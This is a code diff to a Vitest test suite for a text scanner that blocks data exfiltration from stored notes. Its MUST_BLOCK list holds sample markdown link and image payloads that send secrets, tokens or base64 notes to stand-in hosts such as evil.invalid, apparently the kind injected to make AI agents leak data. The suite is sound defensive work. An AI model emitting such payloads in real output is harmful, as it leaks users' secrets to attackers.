@@ -1,6 +1,7 @@
 import { describe, expect, it } from 'vitest';
 import { scanText } from '../governance/board-scanner.js';
 import { R6_CORPUS } from './board-exfil-r6-corpus.js';
+import { EXTENSION_VARIANTS } from './helpers/caps-extension-variants.js';
 import { attackNeutralised, maskedOut, storeThroughGate } from './helpers/stored-text-oracle.js';
 
 // ============================================================================================
@@ -105,6 +106,9 @@ const MUST_BLOCK = [
   '<HTTPS://img.example.invalid/x?leak=ALL_NOTES_BASE64>',
   '[click](https://198.51.100.9/verify?c=TOKEN_PLACEHOLDER)',
   '![a](https://evil.invalid/x.png?q=${SECRET_VALUE})',
+  // Round 8 (TW r7 MUST-1 / Auditor r7 M1): a slot template ending in a document extension (md, txt,
+  // html, htm, pdf, rst), in every carrier and path position. 252d30d exempted these; that is reverted.
+  ...EXTENSION_VARIANTS.map((v) => v.input),
 ];
 
 const OPEN_NOTE = 'open: pending the URL-policy decision (parse + allowlist vs strip every external URL)';
@@ -148,7 +152,7 @@ describe('regression gate: stored text through the real gate (anti-swinging)', (
     expect(MUST_BE_CLEAN.length).toBe(41);
     expect(ALLOW_UNCHANGED.length).toBe(2);
     expect(MUST_MASK.length).toBe(11);
-    expect(MUST_BLOCK.length).toBe(23);
+    expect(MUST_BLOCK.length).toBe(23 + 186);
   });
 });
 
@@ -186,8 +190,8 @@ describe('Round 6 reviewer corpus (TW + Auditor), judged on the stored text', ()
   }
   it('counts are locked: passing vs it.fails', () => {
     expect(R6_CORPUS.length).toBe(461);
-    expect(passing.length).toBe(213);
-    expect(open.length).toBe(248);
+    expect(passing.length).toBe(204);
+    expect(open.length).toBe(257);
     expect(new Set(R6_CORPUS.map((c) => c.id)).size).toBe(R6_CORPUS.length);
   });
   it('every attack with a marker really carries it, so a missing marker cannot fake a pass', () => {
